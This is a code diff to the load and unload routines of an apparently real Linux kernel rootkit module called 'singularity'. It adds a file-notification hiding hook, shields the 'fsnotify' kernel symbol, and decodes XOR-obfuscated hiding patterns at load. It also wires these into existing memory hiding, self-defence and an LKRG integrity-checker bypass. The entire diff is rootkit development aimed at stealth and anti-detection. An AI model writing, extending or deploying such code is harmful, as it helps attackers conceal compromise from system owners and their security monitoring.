@@ -19,6 +19,8 @@
 #include "include/sysrq_hook.h"
 #include "include/selfdefense.h"
 #include "include/mem_hide.h"
+#include "include/hiding_notify.h"
+#include "include/hiding_directory_def.h"
 
 static void sd_snapshot_all(void)
 {
@@ -112,6 +114,8 @@ static void sd_snapshot_all(void)
     sd_protect_symbol("__ia32_sys_pwrite64");
     sd_protect_symbol("__ia32_compat_sys_pwrite64");
     sd_protect_symbol("__x64_sys_ia32_pwrite64");
+
+    sd_protect_symbol("fsnotify");
 }
 
 /* Every init step is a slot in a fixed order; `stage` counts the completed
@@ -123,7 +127,7 @@ static void sd_snapshot_all(void)
  * itself is accumulated as before (any failing step still fails the load);
  * the addition is the rollback. Keep this unwinding block in sync with
  * singularity_exit(). */
-#define NCH_STAGE_MAX 20
+#define NCH_STAGE_MAX 21
 
 static int __init singularity_init(void)
 {
@@ -133,6 +137,9 @@ static int __init singularity_init(void)
     /* v6 F3.1: record our text range FIRST — nch_self() must be correct
      * before any ftrace hook (lkrg_bypass, selfdefense) is installed. */
     sd_init_self_range();
+
+    /* Decode XOR-obfuscated hidden patterns before any hiding hook. */
+    nch_decode_patterns();
 
     /* register_kprobe snapshot happens inside sd_bootstrap_kprobe_hook
      * (direct addr — resolve_sym can't run before the bootstrap hook). */
@@ -241,6 +248,11 @@ static int __init singularity_init(void)
     if (ret) goto fail;
 #endif
     stage = 19;
+#ifndef CORE_MIN
+    ret |= hiding_notify_init();
+    if (ret) goto fail;
+#endif
+    stage = 20;
 
     /* boot_camouflage: not built (see Makefile). Hooking __x64_sys_read via
      * ftrace IPMODIFY crashed the host twice; the read hook in
@@ -259,8 +271,12 @@ static int __init singularity_init(void)
 fail:
     pr_warn("nch: init err (%d/%d)\n", stage, ret);
 #ifndef CORE_MIN
-    if (stage >= 20)
+    if (stage >= 21)
         sysrq_hook_exit();
+#endif
+#ifndef CORE_MIN
+    if (stage >= 20)
+        hiding_notify_exit();
 #endif
 #ifndef MEMHIDE_OFF
     if (stage >= 19)
@@ -335,6 +351,9 @@ static void __exit singularity_exit(void)
 #endif
 #ifndef CORE_MIN
     sysrq_hook_exit();
+#endif
+#ifndef CORE_MIN
+    hiding_notify_exit();
 #endif
 #ifndef CORE_MIN
     taskstats_hook_exit();
